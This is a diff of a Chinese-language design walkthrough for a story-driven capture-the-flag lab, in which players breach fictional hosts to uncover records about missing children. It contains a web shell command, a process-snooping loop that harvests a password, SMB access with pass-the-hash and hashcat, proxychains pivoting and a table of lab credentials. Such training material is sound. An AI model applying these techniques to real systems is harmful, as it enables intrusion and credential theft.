@@ -25,11 +25,20 @@
 | 回覆寄於 2547-01-09 與 01-15，匯入紀錄是 2547-02-11 | 同上，對照處理歷程 | 解釋比它要解釋的那次遷移早一個月 |
 | 三筆附件都是 3 頁只剩 1 頁；其他結案案件一頁不缺 | 「附件目錄卡」 | 需要那些附件 |
 | 死亡結案的附件規定是 2 頁，這三筆卻有 3 頁 | 公告 REC-2555-007，對照「附件目錄卡」 | 每一筆都多一張一般死亡案件不會有的紙 |
+| 第三封來函問的是紀念牆該刻哪個名字，得到的還是同一段回覆 | Farrow 的「來函與回覆」，2554 年 | 沒有新線索。只讓人知道他是誰：跑得最快，會在轉角等大家 |
 | 標示作業送出 4 筆，只有 3 筆找得到案件 | 工單 SUP-3316，對照公告 REC-2555-012 | 可能還有第四筆，不在公開索引上。案號要到信箱才看得到 |
 | 有一間專收結案案件物品的保管室 | 分機表，對照 Okafor 的「來函與回覆」 | 來函問卡片該找誰，答案存在，回覆沒有說 |
 | Madrigal、Eridanus II、Skopje 都已經沒有行政單位，病歷與墓園紀錄沒有遷出 | 案件頁「殖民地」欄的連結，公告 REC-2555-006 | 沒有墳可開，沒有醫師可問，只剩文件 |
 | Wren 從小左撇子，到府看診那天卻用右手畫圖 | Wren 的「來函與回覆」 | 看診看到的可能不是同一個孩子。這裡只能懷疑 |
 | SPARTAN 的出身依新聞處的文字答覆：志願者 | 公告 PA-2555-006 | 官方說法。能不能連起來由玩家決定 |
+
+**看過後面再回頭看才有意思的公告**（第一次看只是公事，不必看懂）：
+
+| 公告 | 後面對上什麼 |
+|---|---|
+| MED-2555-007，培養的手掌不會做原本會的事 | Wren 的右手、夜班紀錄「手不記得怎麼抓」、CAIRN 102 第 4 項 |
+| REC-2555-005，冷凍期間不計年齡 | 106 的低溫懸置：07-B 若還在，仍是十四歲 |
+| REC-2555-011，審閱由最後以本人姓名經手的人負責，臨時人員也算 | 保存排程 4.2、第三個座位 |
 
 **等技術人員進系統的時候，調查員可以排時間線**（公告頁最下面的「歷年公告」，對照案件頁）：
 
@@ -88,6 +97,21 @@ curl "http://TARGET:8080/uploads/shell.phar?c=cat+/opt/webmail/webmail.py"
 - 結案通知的日期分別是 2517-11-24、12-03、12-30，都在移轉單之後。**移轉發生在死亡結案之前。**
 - 三個殖民地的死因用詞完全相同。這一點單獨不成立：通知是同一個單位寫的，可能只是公文用語。要到 CAIRN 102 才有意義。
 - 第 2、3 頁在 2547-02-11 抽出，依據是寄到 `sysadmin` 信箱的一封信，移送單位空白。只有 Farrow 那份在 2547-02-19 歸還，這個日期會在最後一份文件背面再出現一次。
+
+**推理節點：2517 年 9 月就有人知道這些孩子年底前會死**
+
+| 事實 | 出處 |
+|---|---|
+| 三筆內部移轉單都是 2517-09 | 附件，要 shell |
+| 結案日 11-24、12-03、12-30 | 附件，要 shell |
+| Wren 那年十月才開始不舒服，Okafor 十一月剛生病 | Brandt、Dumont 來函，公開網站 |
+| 死亡結案規定兩頁，沒有移轉單；其他結案案件也沒有 | 公告 REC-2555-007、其他附件 |
+
+**因為移轉單早於生病，而且三個殖民地都一樣，所以死亡是事先安排的。** 可能是孩子本人先被移走，也可能是單據先備好，兩種都成立。是哪一種，RELAY 的夜班紀錄才能決定。
+
+- 「死後補單、日期倒填」：編號 0087、0119、0142 對應的結案日是 12-30、12-03、11-24，順序相反。照結案補單不會這樣編號。
+- 「轉院」：九月還沒有生病，十月也是醫師到府看診。
+- Farrow 的發病時間在第一台查不到，但三筆單據與另外兩筆同一批，結論不變。
 
 **調查員現在能說**：「我需要 `sysadmin` 的信箱，要找 2547-02-11 08:40 那封信。」
 
@@ -170,7 +194,7 @@ relay 沒有映射任何 host port，但跟 frontier 在同一個 dmz 網段（1
 - 前一晚 Records 打電話問有沒有人查過 `OCPA-R4-10733`。信箱裡的第四個編號，現在仍有人在盯。
 - 案件索引、遷移紀錄、來信登記簿都在本機的 MariaDB；API 只放四筆測試用，而且 Records 特別要求別放 10733。所以要查 10733，就查資料庫。
 - sandbox 與正式索引同一台伺服器、同一組 root。所以信箱那封「LEDGER sandbox」給的帳密可以用。
-- 同步設定在 `/etc/ledger/`，連帳密也寫在裡面。
+- 同步設定在 `/etc/ledger/`，帳密原本寫在裡面。稽核後值班帳號讀不到，狀況改看 `/api/health`（見第 6 步）。
 - 2554-02-11 有一封 `CR-2547-0031` 的年度提醒被退回。日期跟 Farrow 被重新處理是同一天，代表那天留下的事到 2554 年還沒有結案。`outbound_notices` 裡有同一個編號。
 - 卷宗的其他內容送去 CAIRN，而且只有這台連得到。所以下一站是 CAIRN，要從這台轉過去。
 
@@ -183,7 +207,7 @@ curl http://127.0.0.1:3000/api/cases/2        # Talia Wren，SPINDLE-7-0142
 curl http://127.0.0.1:3000/api/cases/3        # Dominic Farrow，SPINDLE-7-0087
 curl http://127.0.0.1:3000/api/cases/4        # Priya Anand，無 transfer_ref（對照組）
 curl http://127.0.0.1:3000/api/cases/5        # 不是案件，是系統帳號 ledger-cairn-sync
-curl http://127.0.0.1:3000/api/health         # internal_services.archive_fileshare: "degraded"（不給位址）
+curl http://127.0.0.1:3000/api/health         # archive_fileshare：degraded 與 last_checked（不給位址；時間會變，見第 6 步）
 ```
 
 **記下 case_ref↔姓名對照表，後面全程要用**：`OCPA-R4-11902=Okafor`、`11944=Wren`、`11887=Farrow`、`10733=Voight`（Voight 只在 relay DB 背景資料出現，前台搜尋查不到）。
@@ -254,14 +278,23 @@ smbclient //cairn.internal/confidential -U 'sysadmin%094a00b344f30bd97254e462688
 
 `service_accounts` 沒有 CAIRN Records Terminal 的帳密，要去查檔案系統。
 
-### 6. sync.conf
+### 6. 狀態檢查作業洩漏的帳密
+
+`/etc/ledger/sync.conf` 只有 `ledger-sync` 帳號能讀，值班帳號會得到 `Permission denied`。日誌 2547-03-04 說明原因：稽核要求收緊，要看 CAIRN 狀況改看 `/api/health`，每幾分鐘更新一次。
+
+**怎麼想到的**：`/api/health` 的 `last_checked` 一直在變，所以這台主機上有一個作業固定去問 CAIRN。它要登入，就要帶著同一組帳密。檔案讀不到，執行中的指令看得到。
 
 ```bash
-cat /etc/ledger/sync.conf
-# administrator / Records!Access99  ← CAIRN Records Terminal 帳密
+curl -s http://127.0.0.1:3000/api/health      # 隔幾分鐘看兩次，last_checked 會變
+while :; do ps -eo user:12,args | grep '[u]sername='; sleep 1; done
+# ledger-sync  curl ... -d username=administrator -d password=Records!Access99 http://cairn.internal:8080/shares/status
 ```
 
-這組帳密跟 `service_accounts` 是兩條刻意分開的發現管道：`service_accounts` 只給 CAIRN Fileshare（而且是 NT hash，要破或 PtH，見 5b），CAIRN Records Terminal 的帳密要另外在檔案系統裡找，不是同一份文件重複重用。
+作業每輪約 20 秒，休息 160 秒，所以最多等三分鐘。要抄的網址已經不存在，每次都重試到放棄，狀態才會一直是 `degraded`。`pspy` 也看得到。
+
+**沒有別的路**：`backup`、`mysql`、`www-data` 都讀不到設定檔與檢查腳本，資料庫的 `LOAD_FILE()` 回傳 NULL。
+
+這組帳密跟 `service_accounts` 是兩條刻意分開的發現管道：`service_accounts` 只給 CAIRN Fileshare（而且是 NT hash，要破或 PtH，見 5b）。等這一步的時候，資料庫五張表與三個 SMB 分享都可以先看。
 
 ---
 
@@ -395,7 +428,7 @@ proxychains4 curl -b cairn_cookies.txt -X POST cairn.internal:8080/records/106 \
 
 **106 的調閱**：頁面只收案件編號，不收代號，也不收姓名。07-B 對應哪一個編號，見下方「代號還原真名」節點。格式錯不算數；編號不符第一次只警告，第二次起全終端機暫停調閱 15 分鐘，換 session 也一樣。
 
-帳密是第 6 步在 `sync.conf` 找到的合法帳密。**注意 cookie 檔要自己存新的一份**（`cairn_cookies.txt`），不要沿用 webmail 那份 `cookie.txt`——是兩台不同主機、各自獨立的 session。
+帳密是第 6 步從執行中的檢查作業看到的合法帳密。**注意 cookie 檔要自己存新的一份**（`cairn_cookies.txt`），不要沿用 webmail 那份 `cookie.txt`——是兩台不同主機、各自獨立的 session。
 
 **七份文件**（101 到 106，以及 112；107 到 111 是庫房雜務，但 111 有兩行跟第一台的抽頁單對得上）：
 - **101** Disposition Order 2547-014：Petrov 授權「保留、限閱、不銷毀」，並註明 CAIRN 本身是待轉移的 staging mirror，正式除役排程沒真的執行完——解釋了為什麼這台機器資安這麼糟。
@@ -415,7 +448,7 @@ proxychains4 curl -b cairn_cookies.txt -X POST cairn.internal:8080/records/106 \
 
 ### 推理節點：為什麼沒有單位承認 07-B（112）
 
-- 死亡 30 人，每人一具懸置單位，實際用了 31 具，Medical 只簽收 30 具。
+- 死亡 30 人，每人一具懸置單位，實際用了 31 具，Medical 只簽收 30 具。第 4 頁的簽收欄直接並列使用數與簽收數。
 - 除役 12 人，每人一張復健床位，實際只用了 11 張。
 - 合計 75 人沒有錯，所以多出的一具和少掉的一張是同一個人：算在除役，實際在懸置單位裡。
 - 106 說 07-B 進了懸置單位，傷亡紀錄說 11887 除役。所以那個人是 07-B。
@@ -548,6 +581,6 @@ cat /root/cairn_disposition_review.txt
 | `sysadmin` / `Ldgr-Duty#4471` | relay SSH | frontier webmail 收件匣 "LEDGER Terminal Access"（SYS-4419）那封信 |
 | `root` / `S3cretDB!2024` | relay MariaDB | frontier webmail 收件匣另一封；跟 relay `service_accounts` 互相印證 |
 | `backup` / `bkp_9Vq2-Lr7Tz` | relay 「Gateway Maintenance SSH」（獨立的次要路徑） | relay MariaDB `service_accounts` 表（明文） |
-| `administrator` / `Records!Access99` | CAIRN Records Terminal | relay 檔案系統 `/etc/ledger/sync.conf` |
+| `administrator` / `Records!Access99` | CAIRN Records Terminal | relay 執行中的 `check-share.sh`（行程參數） |
 | `sysadmin` / `microfilm`（NT `094a00b344f30bd97254e4626887f893`） | archive SMB（僅此） | relay `service_accounts` 的 CAIRN Fileshare 列存的是 NT hash → `hashcat -m 1000` 破出 `microfilm`，或直接 pass-the-hash（`--pw-nt-hash`） |
 | `cairn_backup_key`（RSA 私鑰）＋通行碼 `VLT-7730-quarry-ember-52` | archive 本機 SSH（唯一路徑，密碼認證被關掉了；`microfilm` 對 SSH 無效） | 金鑰在 archive SMB confidential share；通行碼在終端機封存的 106，用 `OCPA-R4-11887` 調閱 |
